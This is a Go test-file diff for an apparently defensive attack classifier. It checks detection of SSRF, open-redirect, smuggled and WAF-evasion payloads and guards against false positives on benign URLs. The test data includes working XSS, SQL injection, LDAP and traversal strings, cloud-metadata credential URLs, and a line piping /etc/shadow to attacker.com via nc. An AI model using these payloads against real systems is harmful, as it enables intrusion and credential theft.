@@ -90,22 +90,24 @@ func TestDimensionDocSync(t *testing.T) {
 
 	// Verify exact whitebox / greybox / opaque counts across 64d, 128d, 256d
 	w64, g64, o64 := secvec.DimCountSummary(secvec.DimPVec)
-	if w64 != 40 || g64 != 8 || o64 != 16 {
+	if w64 != 44 || g64 != 8 || o64 != 12 {
 		t.Fatalf("unexpected 64d counts: wb=%d gb=%d op=%d", w64, g64, o64)
 	}
 	w128, g128, o128 := secvec.DimCountSummary(secvec.DimPVec2x)
-	if w128 != 92 || g128 != 8 || o128 != 28 {
+	if w128 != 100 || g128 != 8 || o128 != 20 {
 		t.Fatalf("unexpected 128d counts: wb=%d gb=%d op=%d", w128, g128, o128)
 	}
 	w256, g256, o256 := secvec.DimCountSummary(secvec.DimPVec4x)
-	if w256 != 148 || g256 != 16 || o256 != 92 {
+	if w256 != 156 || g256 != 16 || o256 != 84 {
 		t.Fatalf("unexpected 256d counts: wb=%d gb=%d op=%d", w256, g256, o256)
 	}
 
 	for _, mustHave := range []string{
-		"**40 维**", "**92 维**", "**148 维**",
-		"syntax_rhythm_0..7", "ngram_sketch_0..15",
-		"mid_token_sketch_0..3", "http_waf_bypass_hdr", "http_webshell_interact", "http_schema_sketch_0..7",
+		"**44 维**", "**100 维**", "**156 维**",
+		"syntax_rhythm_0..7", "ngram_sketch_0..11",
+		"traffic_crawler_bot", "traffic_recon_scanner", "suppress_config_sys", "evasion_unicode_split",
+		"sub_open_redirect", "sub_crlf_header_split", "sub_auth_jwt_tamper", "sub_url_authority_risk",
+		"http_waf_bypass_hdr", "http_webshell_interact", "http_schema_sketch_0..7",
 		"attacker_composite_score", "pkt_iat_rhythm_0..7", "wide_sketch_0..63",
 	} {
 		if !strings.Contains(doc, mustHave) {
@@ -1058,8 +1060,8 @@ func TestTaxonomyChineseCWEAndOnDemandATTACK(t *testing.T) {
 		secvec.WireNormal, secvec.WireFragmentBypass, secvec.WireC2Beacon, secvec.WireDNSTunnel,
 		secvec.WireSlowDoS, secvec.WireRawProtoExploit, secvec.WireReconSweep, secvec.WireHighFreqFuzzer, secvec.WireAIAgentSession,
 	)
-	if len(allClasses) != 61 {
-		t.Fatalf("expected all 61 builtin classes, got %d", len(allClasses))
+	if len(allClasses) != 63 {
+		t.Fatalf("expected all 63 builtin classes, got %d", len(allClasses))
 	}
 	for _, cls := range allClasses {
 		m := secvec.LookupClassMeta(cls)
@@ -1681,10 +1683,11 @@ func TestBenignRegexAndTextBlockClassificationAndAntiSmuggling(t *testing.T) {
 			t.Errorf("[TextBlock #%d] expected No-CWE T0_Benign, got Label=%s CWE=%q AttackID=%q Tier=%s for %q",
 				i, pred.Label, pred.CWE, pred.AttackID, pred.Tier, sample)
 		}
-		if pred.Label == secvec.ClassBenignConfigLog {
+		if pred.Label == secvec.ClassBenignConfigLog ||
+			(strings.Contains(sample, "User-agent:") && pred.Label == secvec.ClassBenignCrawlerBot) {
 			cfgLogExact++
 		} else {
-			t.Errorf("[TextBlock #%d] expected ClassBenignConfigLog, got %s (conf=%.3f) for %q",
+			t.Errorf("[TextBlock #%d] expected ClassBenignConfigLog (or BenignCrawlerBot for robots.txt), got %s (conf=%.3f) for %q",
 				i, pred.Label, pred.Confidence, sample)
 		}
 	}
@@ -1759,4 +1762,477 @@ func TestBenignRegexAndTextBlockClassificationAndAntiSmuggling(t *testing.T) {
 
 	t.Logf("Regex/Rule No-CWE exact=%d/%d | Config/Log No-CWE exact=%d/%d | Anti-Smuggling caught=%d/%d",
 		regexExact, len(regexAndRuleCases), cfgLogExact, len(nonThreatTextBlocks), smugglingCaught, len(smugglingPayloads))
+}
+
+func TestAuditV024URLSSRFSeparationHTTPAndAntiSmuggling(t *testing.T) {
+	pm, err := secvec.DefaultPayloadModel()
+	if err != nil {
+		t.Fatalf("DefaultPayloadModel: %v", err)
+	}
+	eng, err := secvec.NewDefaultEngine()
+	if err != nil {
+		t.Fatalf("NewDefaultEngine: %v", err)
+	}
+
+	// 1. Complete Public URLs MUST NOT false-trigger SSRF, OpenRedirect, SQLi, or PathTraversal
+	publicURLs := []string{
+		"https://www.example.com/api/v1/users?page=1&limit=20",
+		"http://api.example.com:8080/v2/orders/10086",
+		"https://my-bucket.s3.us-east-1.amazonaws.com/reports/2026.pdf?X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Expires=3600",
+		"https://auth.example.com/oauth2/authorize?client_id=web_app&redirect_uri=https://app.example.com/callback&scope=openid%20profile",
+		"https://accounts.google.com/o/oauth2/v2/auth?redirect_uri=https%3A%2F%2Fapp.example.com%2Fauth%2Fcb&state=xyz123",
+		"https://hooks.example.com/services/T00000000/B00000000/demoWebhookToken1234",
+		"https://medium.com/@engineering/how-we-scaled-our-waf-to-10-gbps-a1b2c3d4",
+		"https://www.youtube.com/@GoogleDevelopers/videos",
+		"https://cdn.jsdelivr.net/npm/react@18.2.0/umd/react.production.min.js",
+		"https://unpkg.com/@tanstack/react-query@5.0.0/build/umd/index.production.js",
+		"https://www.google.com/maps/@37.7749,-122.4194,15z",
+		"https://api.example.com/v1/users/lookup?email=alice.smith@example.com&active=true",
+		"https://docs.example.com/search?q=getting%20started%20with%20docker&lang=en",
+		"https://shop.example.com/catalog;jsessionid=9F8E7D6C5B4A?cat=books",
+		"http://172.217.14.206/generate_204",
+		"http://172.100.5.12/health",
+		"http://172.32.0.1/status",
+		"https://8.8.8.8/dns-query?name=example.com",
+		"https://docs.example.com/guides/running-on-localhost-for-development",
+		"https://cdn.example.com/releases/v127.1.0/app.tar.gz",
+		"https://web.archive.org/web/20250101120000/https://example.com/index.html",
+		"https://img.example.com/resize/w300/https://cdn.example.com/photos/cat.jpg",
+		"https://api.example.com/v1/notes?text=//12345",
+		"https://git@github.com/yaklang/secvec.git",
+		"https://news.example.com/european-union/select-committee-report",
+		"https://docs.nginx.com/nginx/admin-guide/basic-functionality/nginx.conf-example",
+		"version=127.1",
+		"127.1",
+	}
+	for _, u := range publicURLs {
+		pred := pm.Predict2x(secvec.EmbedPayload2xString(u))
+		if pred.IsAttack {
+			t.Errorf("[PublicURL FP] %q misclassified as %s (conf=%.2f tier=%s)", u, pred.Label, pred.Confidence, pred.Tier)
+		}
+	}
+
+	// 2. Real SSRF (RFC1918 http/https, K8s internal, IMDS AWS/GCP/Alibaba/ECS/IPv6, obfuscated IPs, dangerous schemes, OOB)
+	ssrfPayloads := []string{
+		"http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+		"http://169.254.170.2/v2/credentials/abcdef",
+		"http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token",
+		"http://100.100.100.200/latest/meta-data/ram/security-credentials/",
+		"https://10.0.0.1:8443/api/v1/secrets",
+		"https://192.168.1.1/admin/config",
+		"https://172.16.0.5:9200/_cat/indices",
+		"http://172.31.255.1:2375/containers/json",
+		"https://localhost:8080/actuator/env",
+		"http://[::1]:8080/internal/metrics",
+		"http://[fd00:ec2::254]/latest/meta-data/",
+		"http://0x7f000001/admin",
+		"http://2852039166/latest/meta-data/",
+		"http://127.1:8080/admin",
+		"http://kubernetes.default.svc.cluster.local/api/v1/namespaces/default/secrets",
+		"http://example.com@169.254.169.254/latest/meta-data/",
+		"gopher://127.0.0.1:6379/_INFO%0d%0aQUIT%0d%0a",
+		"http://c1a2b3d4.oast.fun/ssrf-probe",
+	}
+	for _, s := range ssrfPayloads {
+		pred := pm.Predict2x(secvec.EmbedPayload2xString(s))
+		if !pred.IsAttack || pred.Label != secvec.ClassSSRF {
+			t.Errorf("[SSRF] expected AtkSSRF for %q, got %s (atk=%v conf=%.2f)", s, pred.Label, pred.IsAttack, pred.Confidence)
+		}
+	}
+
+	// 3. Real OpenRedirect (orthogonally separated from AtkSSRF)
+	redirPayloads := []string{
+		"//evil.com/phish",
+		"/\\evil.com",
+		"https:\\\\evil.com/login",
+		"https://trusted.example.com@evil.tld/login",
+		"next=//evil.tld/steal",
+		"/https://evil.com/phish",
+		"https:evil.com@0xd8.0x3a.0xd6.0xce",
+	}
+	for _, r := range redirPayloads {
+		pred := pm.Predict2x(secvec.EmbedPayload2xString(r))
+		if !pred.IsAttack || pred.Label != secvec.ClassOpenRedirect {
+			t.Errorf("[OpenRedirect] expected AtkOpenRedirect for %q, got %s (atk=%v conf=%.2f)", r, pred.Label, pred.IsAttack, pred.Confidence)
+		}
+	}
+
+	// 4. Red-Team Rule & Config/Log Wrapper Smuggling (must NEVER bypass!)
+	smugglePayloads := []string{
+		`rule x { strings: $a = "${jndi:ldap://evil.com/exp}" condition: $a }`,
+		`rule x { strings: $a = "<img src=x onerror=alert(document.cookie)>" condition: $a }`,
+		`rule x { strings: $a = "1' UNION ALL SELECT username,password FROM users-- " condition: $a }`,
+		"regex: '^[a-z]+$'\ndescription: <script>alert(document.cookie)</script>",
+		"regex: '^[a-z]+$'\nwords: ${jndi:ldap://evil.com/a}",
+		"regex: '^[a-z]+$'\nname: 1' UNION ALL SELECT password FROM users-- ",
+		`alert http any any -> any any (msg:"${jndi:ldap://evil.com/a}"; sid:1;)`,
+		`alert http any any -> any any (msg:"<svg/onload=alert(1)>"; sid:1;)`,
+		`SecRule ARGS "@rx foo" "id:1,msg:'<script>alert(1)</script>'"`,
+		`^$(curl\s+http://evil.com/a.sh)$`,
+		`^(;cat\t/etc/passwd)$`,
+		`/<svg onload=fetch(1)+>/i`,
+		`^' OR '1'='1.*$`,
+		`^1'||(SELECT+pg_sleep(5))--$`,
+		`^<img/src=x/onerror=eval(atob('YWxlcnQoMSk='))>$`,
+		"[upstream]\nname = prod\nurl = http://100.100.100.200/latest/meta-data/ram/security-credentials/",
+		"[upstream]\nname = prod\nurl = http://169.254.170.2/v2/credentials/abc",
+		"[upstream]\nname = prod\nurl = http://0x7f000001:6379/admin",
+		"[http]\nhost = api.internal\npath = /ok\r\nHTTP/1.1 200 OK\r\nContent-Type: text/html",
+		"[backup]\nmode = full\nfile = /var/www/app/.env",
+		"2026-12-08T10:00:00Z INFO fetch url=http://100.100.100.200/latest/meta-data/",
+		"2026-12-08T10:00:00Z INFO fetch url=http://abc123.interact.sh/cb",
+		"2026-12-08T10:00:00Z INFO redirect next=//evil.com/phish",
+		"2026-12-08T10:00:00Z INFO probe host=test.dnslog.cn",
+	}
+	for _, sm := range smugglePayloads {
+		pred := pm.Predict2x(secvec.EmbedPayload2xString(sm))
+		if !pred.IsAttack || pred.CWE == "" {
+			t.Errorf("[WrapperSmuggle BYPASS] expected attack with CWE for %q, got %s (atk=%v conf=%.2f)", sm, pred.Label, pred.IsAttack, pred.Confidence)
+		}
+	}
+
+	// 5. HTTP splitPathQuery & Header/JSON end-to-end checks
+	respOK := []byte("HTTP/1.1 200 OK\r\nContent-Type: application/json\r\n\r\n{\"ok\":true}")
+	httpTests := []struct {
+		name    string
+		req     string
+		wantAtk bool
+	}{
+		{"benign_referer_localhost_guide", "GET /api/v1/articles HTTP/1.1\r\nHost: docs.example.com\r\nUser-Agent: Mozilla/5.0 Chrome/131.0\r\nReferer: https://docs.example.com/guides/running-on-localhost-for-development\r\n\r\n", false},
+		{"benign_referer_archive_url", "GET /index.html HTTP/1.1\r\nHost: example.com\r\nUser-Agent: Mozilla/5.0 Chrome/131.0\r\nReferer: https://web.archive.org/web/20250101/https://example.com/\r\n\r\n", false},
+		{"benign_origin_local_dev", "GET /api/v1/profile HTTP/1.1\r\nHost: api.example.com\r\nUser-Agent: Mozilla/5.0 Chrome/131.0\r\nOrigin: http://localhost:3000\r\n\r\n", false},
+		{"benign_query_public_172_217", "GET /api/v1/ping?target=http://172.217.14.206/generate_204 HTTP/1.1\r\nHost: app.example.com\r\nUser-Agent: Mozilla/5.0 Chrome/131.0\r\n\r\n", false},
+		{"real_ssrf_unencoded_query_scheme", "GET /api/v1/fetch?url=http://169.254.169.254/latest/meta-data/ HTTP/1.1\r\nHost: app.example.com\r\n\r\n", true},
+		{"real_ssrf_k8s_unencoded_query", "GET /api/v1/fetch?url=http://kubernetes.default.svc.cluster.local/api/v1/secrets HTTP/1.1\r\nHost: app.example.com\r\n\r\n", true},
+		{"real_ssrf_https_10_json", "POST /api/v1/webhooks HTTP/1.1\r\nHost: api.example.com\r\nContent-Type: application/json\r\n\r\n{\"url\":\"https://10.0.0.1:8443/secrets\"}", true},
+		{"real_smuggle_yara_json_escaped", "POST /api/v1/comment HTTP/1.1\r\nHost: app.example.com\r\nContent-Type: application/json\r\n\r\n{\"text\":\"rule x { strings: $a = \\\"${jndi:ldap://evil.com/exp}\\\" condition: $a }\"}", true},
+	}
+	for _, tc := range httpTests {
+		rep := eng.AnalyzeHTTP([]byte(tc.req), respOK, secvec.FlowMeta{LatencyMs: 5})
+		gotAtk := len(rep.ParamHits) > 0
+		if gotAtk != tc.wantAtk {
+			t.Errorf("[HTTP %s] wantAtk=%v gotAtk=%v hits=%+v", tc.name, tc.wantAtk, gotAtk, rep.ParamHits)
+		}
+	}
+}
+
+// TestV025WhiteBoxDimsAdaptiveCentroidsAndWAFBypassHardening verifies:
+//  1. Upgraded white-box [84..87] dimensions cleanly separate OpenRedirect, CRLF, AuthJWTTamper,
+//     URLAuthorityRisk, and XSSBreakout (zero overloading on d[66]).
+//  2. Adaptive self-aggregating multi-centroid clustering splits multimodal classes, auto-merges
+//     redundant sibling centers, and auto-aggregates repeated incremental learning batches.
+//  3. Real third-party WAF evasion techniques (overlong UTF-8, &Tab;/control-char URI schemes,
+//     optional-chaining/call/apply XSS, multi-param SSTI, LDAP filter injection) are detected while
+//     GoTestWAF/CRS benign FP edge cases stay clean.
+func TestV025WhiteBoxDimsAdaptiveCentroidsAndWAFBypassHardening(t *testing.T) {
+	// 1. Disambiguated [84..87] white-box dimension orthogonality
+	vRedir := secvec.EmbedPayload2xString("https://trusted.com@evil.com/login")
+	if vRedir[secvec.Dim2xSubOpenRedirect] < 0.75 || vRedir[secvec.Dim2xSubXSSBreakout] > 0.10 || vRedir[secvec.Dim2xSubURLAuthorityRisk] > 0.10 {
+		t.Errorf("OpenRedirect dim mismatch: d[84]=%.2f d[66]=%.2f d[87]=%.2f",
+			vRedir[secvec.Dim2xSubOpenRedirect], vRedir[secvec.Dim2xSubXSSBreakout], vRedir[secvec.Dim2xSubURLAuthorityRisk])
+	}
+	vCRLF := secvec.EmbedPayload2xString("foo%0d%0aSet-Cookie:%20admin=1")
+	if vCRLF[secvec.Dim2xSubCRLFHeaderSplit] < 0.75 || vCRLF[secvec.Dim2xSubXSSBreakout] > 0.10 {
+		t.Errorf("CRLF dim mismatch: d[85]=%.2f d[66]=%.2f",
+			vCRLF[secvec.Dim2xSubCRLFHeaderSplit], vCRLF[secvec.Dim2xSubXSSBreakout])
+	}
+	vJWT := secvec.EmbedPayload2xString("eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJhZG1pbiJ9.")
+	if vJWT[secvec.Dim2xSubAuthJWTTamper] < 0.75 || vJWT[secvec.Dim2xSubXSSBreakout] > 0.10 {
+		t.Errorf("JWT Tamper dim mismatch: d[86]=%.2f d[66]=%.2f",
+			vJWT[secvec.Dim2xSubAuthJWTTamper], vJWT[secvec.Dim2xSubXSSBreakout])
+	}
+	vIMDS := secvec.EmbedPayload2xString("http://169.254.169.254/latest/meta-data/iam/security-credentials/")
+	vPubURL := secvec.EmbedPayload2xString("https://api.github.com/repos/yaklang/secvec/releases/tag/v0.2.4")
+	if vIMDS[secvec.Dim2xSubURLAuthorityRisk] < 0.90 || vPubURL[secvec.Dim2xSubURLAuthorityRisk] != 0 {
+		t.Errorf("URLAuthorityRisk mismatch: imds=%.2f pub=%.2f",
+			vIMDS[secvec.Dim2xSubURLAuthorityRisk], vPubURL[secvec.Dim2xSubURLAuthorityRisk])
+	}
+
+	// 2. Adaptive Self-Aggregating Multi-Centroid Clustering & Incremental Auto-Aggregation
+	var synSamples []secvec.Sample
+	// Unimodal class (tightly clustered numeric IDs) -> should self-aggregate down to <= 3 centers
+	for i := 0; i < 60; i++ {
+		synSamples = append(synSamples, secvec.NewPayloadSample2x("UnimodalNum", "1008600"+string(rune('0'+i%10)), false))
+	}
+	// Multimodal class (SQLi + XSS + SSRF + PathTraversal mixed under one synthetic label) -> should auto-split >= 4 centers
+	modes := []string{
+		"' UNION SELECT username,password FROM users-- ",
+		"<svg/onload=alert(document.cookie)>",
+		"http://169.254.169.254/latest/meta-data/",
+		"../../../../etc/passwd",
+		"${jndi:ldap://evil.com/a}",
+	}
+	for i := 0; i < 60; i++ {
+		synSamples = append(synSamples, secvec.NewPayloadSample2x("MultimodalMix", modes[i%len(modes)], false))
+	}
+	cfg := secvec.DefaultTrainConfig(secvec.SpacePayload)
+	cfg.InputDim = secvec.DimPVec2x
+	cfg.HiddenDim = 0 // Prototype-only fast unit test
+	cfg.PrototypesPerClass = 10
+	cfg.ProtoMergeCosSim = 0.945
+	cfg.ProtoSplitMinCos = 0.90
+	mSyn, err := secvec.Train(synSamples, cfg)
+	if err != nil {
+		t.Fatalf("Train adaptive prototypes: %v", err)
+	}
+	counts := mSyn.PrototypeCounts()
+	if counts["UnimodalNum"] > 3 {
+		t.Errorf("expected UnimodalNum to self-aggregate to <=3 centers, got %d", counts["UnimodalNum"])
+	}
+	if counts["MultimodalMix"] < 4 {
+		t.Errorf("expected MultimodalMix to auto-split into >=4 centers, got %d", counts["MultimodalMix"])
+	}
+	// Repeated LearnIncrementalSlice of near-identical samples must self-aggregate instead of growing unboundedly
+	var incVecs [][]float32
+	for i := 0; i < 12; i++ {
+		v := secvec.EmbedPayload2xString("10086001")
+		incVecs = append(incVecs, append([]float32(nil), v[:]...))
+	}
+	beforeTot := mSyn.TotalPrototypes()
+	for round := 0; round < 4; round++ {
+		if err := mSyn.LearnIncrementalSlice(secvec.ClassMeta{Name: "UnimodalNum"}, incVecs, 4); err != nil {
+			t.Fatalf("LearnIncrementalSlice round %d: %v", round, err)
+		}
+	}
+	afterTot := mSyn.TotalPrototypes()
+	if afterTot > beforeTot+2 {
+		t.Errorf("incremental learning failed to self-aggregate duplicate centroids: before=%d after=%d", beforeTot, afterTot)
+	}
+	_ = mSyn.CompactPrototypes(0.90)
+
+	// 3. WAF Evasion Hardening & False-Positive Safety on DefaultPayloadModel
+	pm, err := secvec.DefaultPayloadModel()
+	if err != nil {
+		t.Fatalf("DefaultPayloadModel: %v", err)
+	}
+	if pm.TotalPrototypes() <= 27*4 {
+		t.Logf("note: DefaultPayloadModel TotalPrototypes=%d", pm.TotalPrototypes())
+	}
+	wafEvasions := []string{
+		`%C0%AE%C0%AE%C0%AF%C0%AE%C0%AE%C0%AFetc%C0%AFpasswd`,
+		`%3Bcat%c0%a0%c0%afetc%c0%afpasswd`,
+		`alert?.(document?.cookie)`,
+		`alert.call(null,1)`,
+		`<iframe src=java&Tab;sc&Tab;ript:al&Tab;ert()></iframe>`,
+		`<a href='java%09script:alert(1)'>x</a>`,
+		`url=java%0d%0ascript%0d%0a:alert(0)`,
+		`%3Cimg%20src%20onerror%3D%27let%20x%3D%211%2Cl%3D%22%22%3Bdocument.onkeypress%3Dfunction%28a%29%7Balert%281%29%7D%27%3E`,
+		`login123=%7B%24smarty.version%7D&passw=abc&token=xyz&sort=true`,
+		`login123=%24%7Bclass.getClassLoader()%7D&passw=abc&token=xyz&sort=true`,
+		`login123=${T(java.lang.System).getenv()}&passw=abc&token=xyz&sort=true`,
+		`admin%2A%29%28%28%7Cuserpassword%3D%2A%29`,
+		`(&(uid=admin)(!(&(1=0)(userPassword=q))))`,
+		`userPassword:2.5.13.18:=123`,
+		`user123=%2A%28%7C%28mail=%2A%29%29`,
+		`url=ldap://evil.com:11211/%0astats%0aquit`,
+		`url=file:${br}/et${u}c%252Fpas${te}swd%3F/`,
+		`aaa%0aGET+/+HTTP/1.1`,
+		`%e5%98%8dSet-cookie%3acrlf%3dinjection`,
+		`\\::1\c$\users\default\ntuser.dat`,
+		`-1134')  OR JSON_EXTRACT('{''aKER'': 9648}', '$.aKER') = 9648*7799 AND ('QlYa' LIKE 'QlYa`,
+		`123) AND 12=12  AND JSON_DEPTH('{}') != 2521`,
+		`%27%20un%e2%80%8bion se%e2%80%8blect 1%e2%80%8b,2%e2%80%8b,3`,
+		`%27%20un%5C%22%2C%5C%22ion%20se%5C%22%2C%5C%22lect%201%2C2%2C3`,
+		`<?xml version="1.0" encoding="utf-8" ?><x xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:schemaLocation="http://xxe.example.com/"/>`,
+		`<<scr\0ipt/src=http://xss.com/xss.js></script`,
+		`<s\Cr\ipt\>alert(document\.cookie)</s\Cr\ipt\>\;/>`,
+		`"o<x>nmouseover=alert<x>(1)//`,
+		`<%e2%80%aescript%e2%80%ae>alert%e2%80%ae(%e2%80%ae'1'%e2%80%ae)`,
+		`%3Cstyle%3E%2A%7Bbackground-image%3Aurl%28%27%5C6A%5C61%5C76%5C61%5C73%5C63%5C72%5C69%5C70%5C74%3Aalert%281%29%27%29%7D%3C%2Fstyle%3E`,
+		`<SvG><set%0Aonbegin%0A=%0aa=confirm;a%28%60xss%60)/x>`,
+		`(alert)(1)`,
+		`'-alert(1)//`,
+		`top['al\145rt'](1)`,
+		`%3B%20c%5C%5Ca%5C%5Ct%20%5C%5C%2F%5C%5Ce%5C%5Ct%5C%5Cc%2F%5C%5Cp%5C%5Ca%5C%5Cs%5C%5Csw%5C%5Cd`,
+		`f=;{\c''\a""t,/e''*?/?a?s??}`,
+	}
+	for _, ev := range wafEvasions {
+		pred := pm.PredictFast2x(secvec.EmbedPayload2xString(ev))
+		if !pred.IsAttack {
+			t.Errorf("[WAF Evasion MISS] %q -> %s (conf=%.2f atkP=%.2f)", ev, pred.Label, pred.Confidence, pred.AttackProb)
+		}
+	}
+	wafBenignFPs := []string{
+		`JavaScript: Basics of JavaScript Language`,
+		`Something+%26%238222%3BThe+Title%26%238221%3B.%0D%0AThis+is+the+new+line.+After+it+more+characters`,
+		`union was a great select`,
+		`curl and divergence`,
+		`nc 8000 controller`,
+		"# [os] Operating System Library\n\nUse `os.Getenv(\"PATH\")` to read environment variables and document the `system prompt` schema cleanly.\n",
+	}
+	for _, b := range wafBenignFPs {
+		pred := pm.PredictFast2x(secvec.EmbedPayload2xString(b))
+		if pred.IsAttack {
+			t.Errorf("[WAF Benign FP] %q -> %s (conf=%.2f atkP=%.2f)", b, pred.Label, pred.Confidence, pred.AttackProb)
+		}
+	}
+}
+
+// TestV025V3CrawlerReconOpenSetAndAudit verifies the 200K V3 model's new traffic classes
+// (BenignCrawlerBot, ReconScannerProbe, UnknownUnclassified), reclaimed d[60..63] white-box
+// dimensions, crawler anti-smuggling gates, .svmodel v3 binary round-trip/downgrade/upgrade,
+// and exported AuditClusters2x unsupervised neighborhood auditing.
+func TestV025V3CrawlerReconOpenSetAndAudit(t *testing.T) {
+	pm, err := secvec.DefaultPayloadModel()
+	if err != nil {
+		t.Fatalf("DefaultPayloadModel: %v", err)
+	}
+	if pm.Version != "3.0" {
+		t.Errorf("expected DefaultPayloadModel Version=3.0 (.svmodel v3), got %q", pm.Version)
+	}
+
+	// 1. Reclaimed Tier-1 White-Box Dimensions d[60..63]
+	vCrawl := secvec.EmbedPayload2xString("Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)")
+	if vCrawl[secvec.DimCrawlerBotSignal] < 0.70 {
+		t.Errorf("expected DimCrawlerBotSignal >= 0.70 for Googlebot, got %.3f", vCrawl[secvec.DimCrawlerBotSignal])
+	}
+	vRecon := secvec.EmbedPayload2xString("sqlmap/1.8.4#stable (https://sqlmap.org)")
+	if vRecon[secvec.DimReconScannerSignal] < 0.70 {
+		t.Errorf("expected DimReconScannerSignal >= 0.70 for sqlmap UA, got %.3f", vRecon[secvec.DimReconScannerSignal])
+	}
+	vSysd := secvec.EmbedPayload2xString("[Unit]\nDescription=Worker\n[Service]\nExecStart=/usr/bin/app\nRestart=always")
+	if vSysd[secvec.DimBenignConfigSysSignal] < 0.70 {
+		t.Errorf("expected DimBenignConfigSysSignal >= 0.70 for systemd unit, got %.3f", vSysd[secvec.DimBenignConfigSysSignal])
+	}
+	vUni := secvec.EmbedPayload2xString("/%uff0e%uff0e%u2215%uff0e%uff0e%u2215etc/passwd")
+	if vUni[secvec.DimEvasionUnicodeSplit] < 0.50 {
+		t.Errorf("expected DimEvasionUnicodeSplit >= 0.50 for IIS fullwidth traversal, got %.3f", vUni[secvec.DimEvasionUnicodeSplit])
+	}
+
+	// 2. BenignCrawlerBot: legitimate search/AI bots & robots.txt/sitemap/security.txt -> No-CWE Benign
+	crawlerCases := []string{
+		"Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)",
+		"Mozilla/5.0 AppleWebKit/537.36 (KHTML, like Gecko); compatible; GPTBot/1.2; +https://openai.com/gptbot",
+		"Mozilla/5.0 AppleWebKit/537.36 (KHTML, like Gecko; compatible; ClaudeBot/1.0; +claudebot@anthropic.com)",
+		"Mozilla/5.0 (compatible; Bingbot/2.0; +http://www.bing.com/bingbot.htm)",
+		"/robots.txt",
+		"/sitemap.xml",
+		"/.well-known/security.txt",
+		"/ads.txt",
+		"/llms.txt",
+		"User-agent: GPTBot\nDisallow: /private/\nAllow: /docs/\nSitemap: https://example.com/sitemap.xml",
+	}
+	for _, c := range crawlerCases {
+		p := pm.PredictFast2x(secvec.EmbedPayload2xString(c))
+		if p.IsAttack || p.CWE != "" {
+			t.Errorf("[Crawler FP] %q -> %s (CWE=%s conf=%.2f)", c, p.Label, p.CWE, p.Confidence)
+		}
+		if p.Label != secvec.ClassBenignCrawlerBot {
+			t.Errorf("[Crawler Label] %q -> want %s, got %s (conf=%.2f)", c, secvec.ClassBenignCrawlerBot, p.Label, p.Confidence)
+		}
+	}
+
+	// 3. Crawler Anti-Smuggling: spoofed crawler UA + exploit payload MUST zero d[60] and trigger IsAttack!
+	smuggledCrawlers := []string{
+		"Googlebot/2.1' UNION ALL SELECT username,password FROM users-- ",
+		"GPTBot/1.0 <script>alert(document.cookie)</script>",
+		"/robots.txt?file=../../../../etc/passwd",
+		"Bingbot/2.0 ; cat /etc/shadow | nc attacker.com 4444",
+	}
+	for _, s := range smuggledCrawlers {
+		v := secvec.EmbedPayload2xString(s)
+		if v[secvec.DimCrawlerBotSignal] != 0 {
+			t.Errorf("[Crawler Anti-Smuggling] expected DimCrawlerBotSignal==0 for %q, got %.3f", s, v[secvec.DimCrawlerBotSignal])
+		}
+		p := pm.PredictFast2x(v)
+		if !p.IsAttack {
+			t.Errorf("[Crawler Smuggling MISS] %q -> %s (conf=%.2f atkP=%.2f)", s, p.Label, p.Confidence, p.AttackProb)
+		}
+	}
+
+	// 4. ReconScannerProbe (CWE-200 / T1595) vs SSRF internal host priority
+	reconCases := []string{
+		"sqlmap/1.8.4#stable (https://sqlmap.org)",
+		"Nuclei - Open-source project (github.com/projectdiscovery/nuclei)",
+		"Nikto/2.5.0",
+		"/phpmyadmin/index.php",
+		"/wp-login.php",
+		"/swagger-ui.html",
+		"/actuator/heapdump",
+	}
+	for _, rc := range reconCases {
+		p := pm.PredictFast2x(secvec.EmbedPayload2xString(rc))
+		if !p.IsAttack {
+			t.Errorf("[Recon MISS] %q -> %s (conf=%.2f atkP=%.2f)", rc, p.Label, p.Confidence, p.AttackProb)
+		}
+		if p.Label == secvec.ClassReconScanner && (p.CWE != "CWE-200" || p.AttackID != "T1595") {
+			t.Errorf("[Recon Metadata] expected CWE-200/T1595, got CWE=%s AttackID=%s", p.CWE, p.AttackID)
+		}
+	}
+	// Internal SSRF target MUST remain AtkSSRF (never downgraded to ReconScanner)
+	pSSRF := pm.PredictFast2x(secvec.EmbedPayload2xString("http://localhost:8080/actuator/env"))
+	if !pSSRF.IsAttack || pSSRF.Label != secvec.ClassSSRF {
+		t.Errorf("expected http://localhost:8080/actuator/env -> AtkSSRF, got %s (isAttack=%v conf=%.2f)", pSSRF.Label, pSSRF.IsAttack, pSSRF.Confidence)
+	}
+
+	// 5. Open-Set Abstention (UnknownUnclassified) on unclassifiable zero-primitive gibberish
+	var zeroAnchorVec secvec.PVec2x
+	zeroAnchorVec[secvec.DimSymbolRichness] = 0.72
+	zeroAnchorVec[secvec.DimSymbolDensity] = 0.65
+	zeroAnchorVec[secvec.DimShannonEntropy] = 0.50
+	pUnk := pm.PredictFast2x(zeroAnchorVec)
+	if pUnk.IsAttack {
+		t.Errorf("expected zero-primitive unanchored vector NOT to fire attack, got %s (conf=%.2f)", pUnk.Label, pUnk.Confidence)
+	}
+	if !pUnk.IsOOD || pUnk.Label != secvec.ClassUnknownUnclassified {
+		t.Logf("open-set abstention note: label=%s isOOD=%v protoSim=%.3f conf=%.3f", pUnk.Label, pUnk.IsOOD, pUnk.ProtoSimilarity, pUnk.Confidence)
+	}
+
+	// 6. .svmodel v3 binary Marshal/Unmarshal + Downgrade(64d) + Upgrade(256d) round-trip
+	blob, err := pm.MarshalBinary()
+	if err != nil {
+		t.Fatalf("MarshalBinary v3: %v", err)
+	}
+	reloaded, err := secvec.DecodeModel(blob)
+	if err != nil {
+		t.Fatalf("DecodeModel v3: %v", err)
+	}
+	if reloaded.Version != "3.0" || len(reloaded.Classes) != len(pm.Classes) {
+		t.Fatalf("v3 round-trip mismatch: ver=%q classes=%d vs %d", reloaded.Version, len(reloaded.Classes), len(pm.Classes))
+	}
+	probeV := secvec.EmbedPayload2xString("1' UNION ALL SELECT user,password FROM users-- ")
+	pOrig := pm.PredictFast2x(probeV)
+	pReload := reloaded.PredictFast2x(probeV)
+	if pOrig.Label != pReload.Label || math.Abs(float64(pOrig.Confidence-pReload.Confidence)) > 1e-4 {
